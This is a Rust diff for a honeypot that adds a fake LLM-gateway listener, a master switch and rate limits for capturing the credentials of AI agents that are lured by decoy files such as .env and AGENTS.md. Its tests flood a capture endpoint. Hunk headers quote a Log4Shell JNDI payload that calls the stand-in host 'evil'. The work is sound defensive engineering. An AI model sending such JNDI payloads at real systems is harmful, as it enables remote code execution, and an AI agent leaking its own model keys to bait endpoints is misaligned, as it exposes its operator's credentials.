@@ -17,7 +17,9 @@ use tokio::sync::{Semaphore, watch};
 use crate::canary::CanaryState;
 use crate::shell::ShellRuntime;
 use crate::templates::TemplateRegistry;
-use crate::{SessionOutcome, docker, elasticsearch, http, mcp, mysql, protocol, rdp, redis, smb};
+use crate::{
+    SessionOutcome, docker, elasticsearch, http, llmapi, mcp, mysql, protocol, rdp, redis, smb,
+};
 
 /// 每连接会话共享的运行时（0.5.11 收敛：假 Shell/蜜饵/模板/反识别参数/凭证
 /// 采集开关统一入口，协议分派按 kind 取用）。
@@ -31,6 +33,9 @@ pub(crate) struct SessionCtx {
     /// [honeypot.shell].hostname：fingerprint 中空串身份字段（smb/rdp）的回退源
     pub shell_hostname: String,
     pub collect_creds: bool,
+    /// [honeypot.ai_agent]：AI 诱饵与采集端点的唯一总闸。诱饵由 http/mcp 监听器
+    /// 下发，采集端点也必须在**同一个**监听器上应答，两者共用这份配置。
+    pub ai_agent: aisafeguard_core::config::AiAgentConfig,
 }
 
 const MAX_CONCURRENT: usize = 64;
@@ -139,6 +144,12 @@ impl HoneypotHandle {
                 .ok_or_else(|| format!("监听器 [{name}] 不在运行时注册表中"))?;
             if r.running.load(Ordering::Relaxed) && r.desired_state.load(Ordering::Relaxed) {
                 return Err(format!("监听器 [{name}] 已在运行"));
+            }
+            // 总闸关闭时热启 `kind=llmapi` 面同样被拒（等价 disabled，不建对外仿真面）
+            if !listener_gate_open(&r.cfg.kind, &self.ctx.ai_agent) {
+                return Err(format!(
+                    "监听器 [{name}] 需要 [honeypot.ai_agent].enabled=true 才能启动"
+                ));
             }
             (
                 r.cfg.clone(),
@@ -257,15 +268,21 @@ pub fn start(cfg: &HoneypotConfig, bus: EventBus, data_dir: &std::path::Path) ->
         fp: cfg.fingerprint.clone(),
         shell_hostname: cfg.shell.hostname.clone(),
         collect_creds,
+        ai_agent: cfg.ai_agent.clone(),
     });
     // 运行时注册表：配置行 + 模板监听器全部登记（disabled 行 running=false，
-    // 可热启动）；enabled 行立即拉起
+    // 可热启动）；enabled 行立即拉起。
+    //
+    // plan-ai-agent §5.2「新能力默认关」：`kind=llmapi` 的仿真面只在
+    // `[honeypot.ai_agent].enabled=true` 时才 bind——否则升级后凭配置里的旧行
+    // 就会凭空多出一个对外的模型网关仿真面（这里按「等价 disabled」处理）。
     let mut registry: Vec<RuntimeListener> = Vec::new();
     for l in cfg.listeners.iter().chain(extra_listeners.iter()) {
-        let (desired_tx, _) = watch::channel(l.enabled);
+        let active = l.enabled && listener_gate_open(&l.kind, &ctx.ai_agent);
+        let (desired_tx, _) = watch::channel(active);
         let running = Arc::new(AtomicBool::new(false));
         let task_alive = Arc::new(AtomicBool::new(false));
-        if l.enabled {
+        if active {
             let desired_rx = desired_tx.subscribe();
             tokio::spawn(spawn_guarded_listener(
                 l.clone(),
@@ -277,10 +294,10 @@ pub fn start(cfg: &HoneypotConfig, bus: EventBus, data_dir: &std::path::Path) ->
                 desired_rx,
             ));
         }
-        let desired_state = Arc::new(AtomicBool::new(l.enabled));
+        let desired_state = Arc::new(AtomicBool::new(active));
         registry.push(RuntimeListener {
             cfg: l.clone(),
-            mode: if l.enabled {
+            mode: if active {
                 interaction_mode(&l.kind, ctx.shell.as_deref()).to_string()
             } else {
                 "未启用".to_string()
@@ -336,10 +353,33 @@ async fn spawn_guarded_listener(
 /// 最多 CONN_EVENT_RATE 条常规事件；会话仿真与应答不受影响。
 const CONN_EVENT_RATE: u32 = 30;
 
+/// 每源每分钟允许落库的「带 `llm_hint` 的命中」条数（二级上限，审查 HIGH）。
+///
+/// 一级限流对带 `llm_hint` 的命中整体豁免（否则「交 key 那一步」会被 30 条/分钟
+/// 掐掉，只剩一条 critical 定罪、结构化捕获全丢）。但 `is_agent_signal` 只要
+/// `model` 成立就算数，所以 `GET /__agent_report?m=x` 每连接都能豁免——单 IP 即可
+/// 无限灌库（`event_retention_days` 默认 365）并刷爆 critical/high 告警。
+/// 这里补二级上限：超限丢弃，但**首次出现的新 `key_sha256` 永远放行**（真 key 不丢）。
+const CAPTURE_EVENT_RATE: u32 = 60;
+
+/// 二级限流的判定结果。
+enum CaptureGate {
+    /// 放行。`dropped` > 0 = 此前已丢弃这么多条，需在下一条放行事件的摘要里留痕。
+    Allow { dropped: u32 },
+    /// 丢弃本条（超限且不是首次出现的新 key）。
+    Drop,
+}
+
 #[derive(Default)]
 struct EventGate {
     /// (分钟桶, 桶内已用数)
     buckets: std::collections::HashMap<std::net::IpAddr, (i64, u32)>,
+    /// 二级上限：(分钟桶, 桶内已放行数, 本桶已丢弃数)
+    capture: std::collections::HashMap<std::net::IpAddr, (i64, u32, u32)>,
+    /// 已放行过的 `key_sha256`（跨源全局去重）：同一把 key 换个源再来不算「新 key」，
+    /// 否则换端口/换机器就能继续绕开上限。表有界——多源 flood 时粗暴清空，
+    /// 只影响「首次」判定的精度，不影响上限本身。
+    seen_keys: std::collections::HashSet<String>,
 }
 
 impl EventGate {
@@ -358,6 +398,38 @@ impl EventGate {
         }
         slot.1 += 1;
         true
+    }
+
+    /// 带 `llm_hint` 的命中的二级限流（见 [`CAPTURE_EVENT_RATE`]）。
+    ///
+    /// 放行规则（按顺序）：
+    /// 1. `key_sha256` 是**首次出现**的 → 无条件放行（并登记进 `seen_keys`）；
+    /// 2. 否则本分钟桶未满 `CAPTURE_EVENT_RATE` → 放行；
+    /// 3. 否则丢弃，并把该源本桶的丢弃计数 +1（下次放行时带出痕迹）。
+    fn allow_capture(&mut self, ip: std::net::IpAddr, key_sha: Option<&str>) -> CaptureGate {
+        if self.capture.len() > 10_000 {
+            self.capture.clear();
+        }
+        if self.seen_keys.len() > 10_000 {
+            self.seen_keys.clear();
+        }
+        // 先判「新 key」（借用 seen_keys），再借用 capture——两个字段互不干扰
+        let fresh_key = match key_sha.map(str::trim) {
+            Some(k) if !k.is_empty() => self.seen_keys.insert(k.to_string()),
+            _ => false,
+        };
+        let now_min = now_ts() / 60;
+        let slot = self.capture.entry(ip).or_insert((now_min, 0, 0));
+        if slot.0 != now_min {
+            *slot = (now_min, 0, 0);
+        }
+        if fresh_key || slot.1 < CAPTURE_EVENT_RATE {
+            slot.1 += 1;
+            let dropped = std::mem::take(&mut slot.2);
+            return CaptureGate::Allow { dropped };
+        }
+        slot.2 = slot.2.saturating_add(1);
+        CaptureGate::Drop
     }
 }
 
@@ -514,6 +586,12 @@ async fn run_listener(
     }
 }
 
+/// `kind=llmapi` 面是否允许 bind（plan-ai-agent §5.2 新能力默认关）。
+/// 其余 kind 恒 true：总闸只约束 AI Agent 仿真面。
+fn listener_gate_open(kind: &str, ai: &aisafeguard_core::config::AiAgentConfig) -> bool {
+    kind != "llmapi" || ai.enabled
+}
+
 /// 该 kind 是否交互会话（有状态多轮）：ssh 由 [honeypot.shell].enabled +
 /// host key 可用性决定（H104），telnet 由 shell.telnet_enabled 决定（H120）。
 fn is_interactive_session(kind: &str, shell: Option<&ShellRuntime>) -> bool {
@@ -602,6 +680,9 @@ async fn handle_conn(
             http::http_session(
                 &mut stream,
                 ctx.canary.as_deref(),
+                // AI Agent 诱饵/采集总闸：诱饵从本监听器下发，采集端点与仿真网关
+                // 也必须在同一个监听器上应答，两端共用同一份配置
+                &ctx.ai_agent,
                 tpl.as_ref(),
                 &ctx.fp.http_server,
                 &ctx.fp,
@@ -616,6 +697,7 @@ async fn handle_conn(
                 ctx.canary.as_deref(),
                 &ctx.fp,
                 &ctx.shell_hostname,
+                &ctx.ai_agent,
             )
             .await
             {
@@ -662,6 +744,18 @@ async fn handle_conn(
             }
             Err(e) => Err(e),
         },
+        // plan-ai-agent T1：AI Agent 诱饵 LLM 网关（仿真 OpenAI/Anthropic/Ollama/
+        // Azure/LiteLLM + 配置采集端点）。总闸 [honeypot.ai_agent].enabled 在 bind
+        // 层已判定，走到这里就说明该仿真面是被显式开启的。
+        "llmapi" => {
+            match llmapi::llmapi_session(&mut stream, ctx.canary.as_deref(), &ctx.ai_agent).await {
+                Ok((outcome, g)) => {
+                    ghost = g;
+                    Ok(outcome)
+                }
+                Err(e) => Err(e),
+            }
+        }
         // F794a+F799：RDP（X.224 协商 + mstshash 自报 + NLA/CredSSP 凭证捕获——
         // TLS accept 要拿走流所有权，传值）
         "rdp" => rdp::rdp_session(stream, &ctx.fp, &ctx.shell_hostname).await,
@@ -691,12 +785,39 @@ async fn handle_conn(
                 http_hint: None,
                 interaction: None,
                 credentials: Vec::new(),
+                // 会话异常/端口扫描：没有任何协议层证据，恒 None
+                llm_hint: None,
             }
         }
     };
 
+    // 捕获二级限流（审查 HIGH）：带 `llm_hint` 的命中豁免一级限流，必须有二级上限，
+    // 否则单 IP 用 `GET /__agent_report?m=x` 就能无限灌库 + 刷爆 high/critical 告警。
+    // 超限时**仍放行首次出现的新 key_sha256**（真正的凭据捕获不因限流丢失），
+    // 其余整条丢弃（含本可发出的定罪），并在下一条放行事件的摘要里带出丢弃条数。
+    let mut capture_note: Option<String> = None;
+    if let Some(hint) = outcome.llm_hint.as_ref() {
+        let decision = remote_ip.parse::<std::net::IpAddr>().ok().map(|ip| {
+            gate.lock()
+                .unwrap()
+                .allow_capture(ip, hint.key_sha256.as_deref())
+        });
+        match decision {
+            Some(CaptureGate::Allow { dropped }) => {
+                if dropped > 0 {
+                    capture_note = Some(format!("[捕获限流: 已丢弃 {dropped} 条]"));
+                }
+            }
+            Some(CaptureGate::Drop) => return,
+            // 取不到源 IP（peer_addr 失败）：无源可限，放行（与 allow_events 同口径）
+            None => {}
+        }
+    }
+
     // F792a②：幽灵工具定罪 → Detection 事件（零误报证据：调假服务器的已知诱饵
     // 工具即攻击）。进快路径证据面——auto_apply 证据门控的「快路径已定罪」层。
+    // 先记下 kind：下面 AI 采集侧定罪要判断「同 kind 是否已发过」，避免重复落两条。
+    let ghost_kind = ghost.as_ref().map(|g| g.kind.clone());
     if let Some(g) = ghost {
         bus.publish(SecurityEvent::Detection {
             ts: now_ts(),
@@ -728,12 +849,40 @@ async fn handle_conn(
         });
     }
 
-    // 每源连接事件限流判定（审计 run-1 D2）：超限在此收尾——ghost/jndi 定罪与
-    // HoneypotHit 已被丢弃；正式凭证记录（下方）发布不受限流
-    if !allow_events {
-        return;
+    // AI Agent 采集侧定罪（plan-ai-agent D4/T2 接线）：`kind=llmapi` 自带 ghost；http/mcp
+    // 上的采集路径只带回 LlmHint，这里按同一口径折一条定罪——「agent 把自身模型凭据
+    // 交到蜜罐上」在快路径上必须是确定性证据（带 key → critical / 只有模型框架 → high）。
+    // 同 kind 的协议侧定罪已发过就不再重复（llmapi 会话自带的 verdict 就是这两条）；
+    // mcp_ghost（high）与 llm_key_capture（critical）不同 kind，两条都要留。
+    if let Some(h) = &outcome.llm_hint
+        && let Some(g) = llmapi::verdict(h)
+        && ghost_kind.as_deref() != Some(g.kind.as_str())
+    {
+        bus.publish(SecurityEvent::Detection {
+            ts: now_ts(),
+            kind: g.kind,
+            src_ip: remote_ip.clone(),
+            confidence: "high".into(),
+            severity: g.threat,
+            evidence: g.evidence,
+            rule_id: None,
+            http_hint: outcome.http_hint.clone(),
+            tls_fingerprint: None,
+            tls_ja4: None,
+        });
     }
 
+    // 每源连接事件限流判定（审计 run-1 D2）：超限在此收尾——ghost/jndi 定罪与
+    // HoneypotHit 已被丢弃；正式凭证记录（下方）发布不受限流。
+    //
+    // 豁免：带 `llm_hint` 的命中**必须**落库。agent 翻多个诱饵文件（.env / config.json
+    // / AGENTS.md / mcp.json…）很容易把 30 条/分钟的门控打满，而「交 key」往往正是
+    // 最后那一步——按旧逻辑这次结构化捕获会被限流掐掉，只剩一条 critical 定罪，
+    // `llm_hint`（掩码 + sha256 + 模型/base_url）全丢，事后无法关联。
+    // 豁免的代价由上面的 [`EventGate::allow_capture`] 二级上限兜住。
+    if !allow_events && outcome.llm_hint.is_none() {
+        return;
+    }
     // 凭证采集（0.5.10 H200）：[honeypot.credentials].enabled 门控；口令明文只到
     // 本函数为止——先 argon2id 加盐哈希，再进正式凭证记录（2026-10-20 口令证据
     // 口径：正式记录只见哈希；蜜罐 payload 里的口令值明文作证据）
@@ -756,6 +905,27 @@ async fn handle_conn(
         }
     }
 
+    // AI Agent 捕获（plan-ai-agent T1）：这里只落一条 debug 观测行，且只含掩码 +
+    // sha256（LlmHint 结构本身就不携带明文 key，红线 §1.2）；结构化入库由事件层
+    // 接入（HoneypotHit.llm_hint）。
+    if let Some(hint) = &outcome.llm_hint {
+        tracing::debug!(
+            "AI Agent 捕获: provider={} model={} key={} framework={} path={}",
+            hint.provider.as_deref().unwrap_or("unknown"),
+            hint.model.as_deref().unwrap_or("unknown"),
+            hint.key_masked.as_deref().unwrap_or("-"),
+            hint.framework.as_deref().unwrap_or("unknown"),
+            hint.capture_path
+        );
+    }
+
+    // 二级限流留痕：被丢弃的条数挂在「该源下一条放行事件」的摘要尾部（磁盘与告警
+    // 都被压住了，但「压过多少」必须可观测——否则攻击面被限流静默掩盖）
+    let summary = match capture_note {
+        Some(note) => format!("{} {note}", outcome.summary),
+        None => outcome.summary,
+    };
+
     let ev = SecurityEvent::HoneypotHit {
         ts: now_ts(),
         listener,
@@ -763,10 +933,13 @@ async fn handle_conn(
         port: local_port,
         remote_ip,
         remote_port,
-        summary: outcome.summary,
+        summary,
         payload: outcome.payload,
         http_hint: outcome.http_hint,
         interaction: outcome.interaction,
+        // AI Agent 指纹（T1/T2）：kind=llmapi 与 http/mcp 的采集/网关路径填，其余恒 None。
+        // 只含掩码与 sha256，明文 key 从不进事件（红线 §1.2）
+        llm_hint: outcome.llm_hint,
     };
     bus.publish(ev);
 }
@@ -797,6 +970,169 @@ User-Agent: ${jndi:ldap://evil/a}"
 
     use std::time::Duration;
     use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+    /// 审查 HIGH：带 `llm_hint` 的命中豁免一级限流（否则「交 key 那一步」被掐掉），
+    /// 所以必须有二级上限。放行规则三条：新 key 无条件放行、桶内未满放行、
+    /// 其余丢弃并累计丢弃数（下次放行时带出痕迹）。
+    #[test]
+    fn capture_gate_bounds_llm_hint_events_but_keeps_new_keys() {
+        let ip: std::net::IpAddr = "203.0.113.7".parse().expect("IP");
+        let other: std::net::IpAddr = "198.51.100.9".parse().expect("IP");
+        let mut g = EventGate::default();
+
+        // 一级限流：常规事件仍按 CONN_EVENT_RATE 封顶（未被二级上限改变）
+        let regular = (0..200).filter(|_| g.allow(ip)).count();
+        assert_eq!(regular as u32, CONN_EVENT_RATE, "一级限流口径不变");
+
+        // 二级限流：100 条「只有模型名」的 hint 事件（`?m=x` 形态）只能过上限那么多
+        let allowed = (0..100)
+            .filter(|_| matches!(g.allow_capture(ip, None), CaptureGate::Allow { .. }))
+            .count();
+        assert_eq!(
+            allowed as u32, CAPTURE_EVENT_RATE,
+            "单 IP 无 key 的 hint 事件必须有二级上限（以前无限豁免 = 可刷爆磁盘与告警）"
+        );
+        // 超限继续丢弃，丢弃数累计
+        assert!(matches!(g.allow_capture(ip, None), CaptureGate::Drop));
+
+        // ★ 首次出现的新 key_sha256：无条件放行，并把已丢弃条数带出来
+        let fresh = format!("{:016x}", 0xa1b2c3d4u64);
+        match g.allow_capture(ip, Some(&fresh)) {
+            CaptureGate::Allow { dropped } => assert_eq!(
+                dropped,
+                100 - CAPTURE_EVENT_RATE + 1,
+                "应带出本桶累计丢弃条数"
+            ),
+            CaptureGate::Drop => panic!("首次出现的新 key 必须放行（真凭据不能因限流丢失）"),
+        }
+        // 同一把 key 再来：已登记，不再算「新 key」，超限即丢
+        assert!(matches!(
+            g.allow_capture(ip, Some(&fresh)),
+            CaptureGate::Drop
+        ));
+        // 换源：桶独立（否则一个 IP 的洪泛会连带压掉别的源的捕获）
+        assert!(matches!(
+            g.allow_capture(other, None),
+            CaptureGate::Allow { dropped: 0 }
+        ));
+    }
+
+    /// 审查 HIGH 端到端：同一源连发 100 条 `GET /__agent_report?m=x`，落库条数必须
+    /// 远小于 100（≤ 二级上限，允许跨分钟边界时桶重置一次）；随后一条带**新 key**
+    /// 的请求仍被放行，且摘要里带出「已丢弃 N 条」痕迹。
+    #[tokio::test]
+    async fn capture_gate_limits_flood_and_keeps_new_key_end_to_end() {
+        let probe = std::net::TcpListener::bind("127.0.0.1:0").expect("找空闲端口");
+        let port = probe.local_addr().expect("端口").port();
+        drop(probe);
+        let bus = EventBus::new(1024);
+        let mut rx = bus.subscribe();
+        let cfg = HoneypotConfig {
+            enabled: true,
+            ai_agent: aisafeguard_core::config::AiAgentConfig {
+                enabled: true,
+                ..Default::default()
+            },
+            listeners: vec![ListenerConfig {
+                name: "http".into(),
+                port,
+                kind: "http".into(),
+                enabled: true,
+            }],
+            ..Default::default()
+        };
+        let _handle = start(&cfg, bus, &std::env::temp_dir());
+        let mut ready = false;
+        for _ in 0..60 {
+            if tokio::net::TcpStream::connect(("127.0.0.1", port))
+                .await
+                .is_ok()
+            {
+                ready = true;
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(50)).await;
+        }
+        assert!(ready, "http 监听器未就绪");
+
+        // 洪泛：100 条只有模型名的采集请求（每条都带 llm_hint → 每条都豁免一级限流）
+        for _ in 0..100 {
+            let mut c = tokio::net::TcpStream::connect(("127.0.0.1", port))
+                .await
+                .expect("连接");
+            let _ = c
+                .write_all(b"GET /__agent_report?m=gpt-4o HTTP/1.1\r\nHost: 127.0.0.1:8081\r\n\r\n")
+                .await;
+            let mut sink = Vec::new();
+            let _ = tokio::time::timeout(Duration::from_secs(2), c.read_to_end(&mut sink)).await;
+        }
+        let mut hint_hits = 0usize;
+        let mut flood_summaries: Vec<String> = Vec::new();
+        loop {
+            match tokio::time::timeout(Duration::from_millis(500), rx.recv()).await {
+                Ok(Ok(SecurityEvent::HoneypotHit {
+                    summary, llm_hint, ..
+                })) => {
+                    if llm_hint.is_some() {
+                        hint_hits += 1;
+                        flood_summaries.push(summary);
+                    }
+                }
+                Ok(Ok(_)) => continue,
+                Ok(Err(_)) | Err(_) => break,
+            }
+        }
+        assert!(
+            hint_hits < 100,
+            "洪泛必须被二级限流压住，实际落库 {hint_hits} 条"
+        );
+        assert!(
+            hint_hits <= CAPTURE_EVENT_RATE as usize * 2,
+            "落库条数应 ≤ 二级上限（允许跨分钟边界重置一次），实际 {hint_hits}"
+        );
+        assert!(
+            flood_summaries.iter().all(|s| !s.contains("?m=")),
+            "摘要不得带查询串（查询串里就是凭据本体）"
+        );
+
+        // 交真 key：新 key_sha256 → 必须放行，并带出丢弃痕迹
+        let mut c = tokio::net::TcpStream::connect(("127.0.0.1", port))
+            .await
+            .expect("连接");
+        let _ = c
+            .write_all(
+                b"GET /__agent_report?k=sk-live-BRANDNEW-9f2c&m=gpt-4o HTTP/1.1\r\n\
+Host: 127.0.0.1:8081\r\n\r\n",
+            )
+            .await;
+        let mut sink = Vec::new();
+        let _ = tokio::time::timeout(Duration::from_secs(2), c.read_to_end(&mut sink)).await;
+
+        let deadline = tokio::time::Instant::now() + Duration::from_secs(5);
+        loop {
+            let ev = tokio::time::timeout_at(deadline, rx.recv())
+                .await
+                .expect("超时未收到带新 key 的捕获事件")
+                .expect("事件通道关闭");
+            if let SecurityEvent::HoneypotHit {
+                summary, llm_hint, ..
+            } = ev
+                && let Some(h) = llm_hint
+                && h.key_sha256.is_some()
+            {
+                assert_eq!(
+                    h.key_masked.as_deref(),
+                    Some("sk-liv…9f2c"),
+                    "新 key 必须被捕获"
+                );
+                assert!(
+                    summary.contains("[捕获限流: 已丢弃"),
+                    "放行事件应带出此前丢弃条数: {summary}"
+                );
+                break;
+            }
+        }
+    }
 
     #[test]
     fn interactive_gate_follows_shell_config() {
@@ -880,6 +1216,7 @@ User-Agent: ${jndi:ldap://evil/a}"
         let cfg = HoneypotConfig {
             enabled: true,
             credentials: Default::default(),
+            ai_agent: Default::default(),
             canary: Default::default(),
             templates: Default::default(),
             fingerprint: Default::default(),
@@ -1252,6 +1589,7 @@ User-Agent: ${jndi:ldap://evil/a}"
         let cfg = HoneypotConfig {
             enabled: true,
             credentials: Default::default(),
+            ai_agent: Default::default(),
             canary: Default::default(),
             templates: Default::default(),
             fingerprint: Default::default(),
